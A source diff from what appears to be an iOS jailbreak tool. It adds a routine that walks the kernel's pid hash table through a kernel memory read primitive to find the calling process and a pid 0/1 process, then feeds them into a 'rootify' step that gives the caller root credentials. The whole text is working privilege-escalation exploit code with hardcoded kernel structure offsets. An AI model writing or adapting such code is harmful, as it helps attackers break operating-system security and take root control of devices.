@@ -305,6 +305,116 @@ static int JBAllProcCandidateMatches(uint64_t allproc, uint64_t *headOut,
     return 1;
 }
 
+/* The exact kernel's SMR pid hash maps a hashed PID to its process without
+ * walking allproc. The descriptor slot is a static zero that boot fills
+ * with (shift << 48) | hash-table bits; a bucket link points 0xa0 bytes
+ * into a process, the PID sits at link - 0x40, and proc_ro sits at
+ * proc + 0x18. Self-identifying: the walk succeeds only when our own
+ * getpid() appears in the chain, so a wrong slot cannot validate. */
+static uint32_t JBPidHashMix(uint32_t pid)
+{
+    pid ^= pid >> 16;
+    pid *= UINT32_C(0x7feb352d);
+    pid ^= pid >> 15;
+    pid *= UINT32_C(0x846ca68b);
+    pid ^= pid >> 16;
+    return pid;
+}
+
+static int JBFindSelfViaPidHash(uint64_t slide, uint64_t *selfProcOut,
+                                uint64_t *rootProcOut, jb_log_block_t logger)
+{
+    const JBiOS27Offsets *o = &kJBiOS27Offsets;
+    uint32_t want = (uint32_t)getpid();
+    for (unsigned i = 0; i < JB_PIDHASH_CANDIDATE_COUNT; i++) {
+        uint64_t slot = kJBPidHashCandidates[i] + slide;
+        uint64_t descriptor = 0;
+        if (JBBulkRead64(slot, &descriptor) != KRWStatusOK) continue;
+        if (!descriptor) continue;
+        unsigned shift = (unsigned)((descriptor >> 48) & 0xff);
+        if (shift < 32 || shift > 63) {
+            JBLog(logger, @"JB PIDHASH slot %u shift %u out of range", i,
+                shift);
+            continue;
+        }
+        uint64_t mask = UINT64_MAX >> shift;
+        uint64_t hashTable = descriptor | UINT64_C(0x00ff000000000000);
+        if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0 ||
+            !JBIsKernelPointer(hashTable) || (hashTable & 7) != 0) {
+            JBLog(logger, @"JB PIDHASH slot %u mask 0x%llx rejected", i,
+                mask);
+            continue;
+        }
+        uint32_t index = JBPidHashMix(want) & (uint32_t)mask;
+        uint64_t rawLink = 0;
+        if (JBBulkRead64(hashTable + (uint64_t)index * 8, &rawLink) !=
+            KRWStatusOK) {
+            continue;
+        }
+        uint64_t selfProc = 0, rootProc = 0;
+        for (unsigned depth = 0; depth < 16 && rawLink; depth++) {
+            uint64_t link = JBCanonicalize39(rawLink);
+            if (!JBIsKernelPointer(link) || (link & 7) != 0 || link < 0xa0) {
+                break;
+            }
+            uint32_t pid = 0;
+            if (JBBulkRead32(link - 0x40, &pid) != KRWStatusOK) break;
+            if (pid == want) {
+                selfProc = link - 0xa0;
+                /* Keep walking one process deeper for a root-cred source:
+                 * pid 0/1 beats any other entry in the same bucket, and
+                 * the empty-chain case falls back to the direct slots
+                 * below. */
+            } else if (pid <= 1 && !rootProc) {
+                rootProc = link - 0xa0;
+                JBLog(logger, @"JB PIDHASH root proc 0x%016llx pid=%u",
+                    rootProc, pid);
+            }
+            uint64_t next = 0;
+            if (JBBulkRead64(link, &next) != KRWStatusOK) break;
+            rawLink = next;
+        }
+        if (!selfProc) {
+            JBLog(logger, @"JB PIDHASH slot %u pid %u absent from bucket "
+                "index %u", i, want, index);
+            continue;
+        }
+        if (!rootProc) {
+            /* Same-bucket root proc is not guaranteed; probe the obvious
+             * pids directly through the hash. */
+            for (unsigned rootPid = 0; rootPid <= 1 && !rootProc;
+                 rootPid++) {
+                uint32_t idx = JBPidHashMix(rootPid) & (uint32_t)mask;
+                uint64_t link = 0;
+                if (JBBulkRead64(hashTable + (uint64_t)idx * 8, &link) !=
+                    KRWStatusOK) continue;
+                for (unsigned depth = 0; depth < 16 && link; depth++) {
+                    uint64_t cur = JBCanonicalize39(link);
+                    if (!JBIsKernelPointer(cur) || (cur & 7) != 0 ||
+                        cur < 0xa0) break;
+                    uint32_t pid = 0;
+                    if (JBBulkRead32(cur - 0x40, &pid) != KRWStatusOK) break;
+                    if (pid == rootPid) {
+                        rootProc = cur - 0xa0;
+                        JBLog(logger, @"JB PIDHASH root proc 0x%016llx "
+                            "pid=%u (direct)", rootProc, pid);
+                        break;
+                    }
+                    uint64_t next = 0;
+                    if (JBBulkRead64(cur, &next) != KRWStatusOK) break;
+                    link = next;
+                }
+            }
+        }
+        *selfProcOut = selfProc;
+        *rootProcOut = rootProc;
+        JBLog(logger, @"JB PIDHASH slot %u self=0x%016llx root=0x%016llx "
+            "shift=%u mask=%llx", i, selfProc, rootProc, shift, mask);
+        return KRWStatusOK;
+    }
+    return JBFail(@"no pid_hash candidate validated");
+}
+
 /* Probes kernproc slot candidates: each holds a proc_t written at boot.
  * The pointed-to proc0's le_prev (proc + proc_list_prev) stores
  * &allproc.lh_first, which equals &allproc because lh_first is the
@@ -727,6 +837,7 @@ int jb_rootify_self(jb_log_block_t logger)
     }
     uint64_t allproc = 0, kernProc = 0;
     uint64_t procRO = 0, task = 0, map = 0, pmap = 0;
+    uint64_t selfProc = 0;
     JBLog(logger, @"JB BEGIN slide=0x%016llx", info.kernelSlide);
     JBLog(logger, @"JB PRE getuid=%d getpid=%d", (int)getuid(),
         (int)getpid());
@@ -742,23 +853,37 @@ int jb_rootify_self(jb_log_block_t logger)
         JBLog(logger, @"JB BULK session unavailable, falling back to sealed reads");
     }
 
-    status = JBResolveAllProc(info.kernelSlide, &allproc, logger);
+    /* Primary: the SMR pid hash locates our own process and a root-cred
+     * source without needing allproc, and self-validates through our PID.
+     * Fallback: the static allproc candidate table. */
+    uint64_t pidHashRoot = 0;
+    status = JBFindSelfViaPidHash(info.kernelSlide, &selfProc, &pidHashRoot,
+                                  logger);
     if (status == KRWStatusOK) {
-        status = JBFindRootCredSource(allproc, &kernProc, logger);
+        kernProc = pidHashRoot;
+    } else {
+        JBLog(logger, @"JB PIDHASH unavailable, falling back to allproc");
+        status = JBResolveAllProc(info.kernelSlide, &allproc, logger);
+        if (status == KRWStatusOK) {
+            status = JBFindRootCredSource(allproc, &kernProc, logger);
+        }
+        if (status == KRWStatusOK) {
+            status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen,
+                                    logger);
+        }
     }
     if (status == KRWStatusOK) {
-        uint64_t selfProc = 0;
-        status = JBFindSelfProc(allproc, &selfProc, bulkSessionOpen, logger);
-        if (status == KRWStatusOK) {
-            status = JBResolveObjects(selfProc, &procRO, &task, &map, &pmap,
-                                      logger);
-        }
+        status = JBResolveObjects(selfProc, &procRO, &task, &map, &pmap,
+                                  logger);
     }
     if (bulkSessionOpen) {
         krw_kread_bulk_session_end();
         bulkSessionOpen = NO;
     }
     if (status != KRWStatusOK) return status;
+    if (!kernProc) {
+        return JBFail(@"root-credential source was not located");
+    }
 
     status = JBRootCredential(kernProc, procRO, logger);
     if (status != KRWStatusOK) return status;
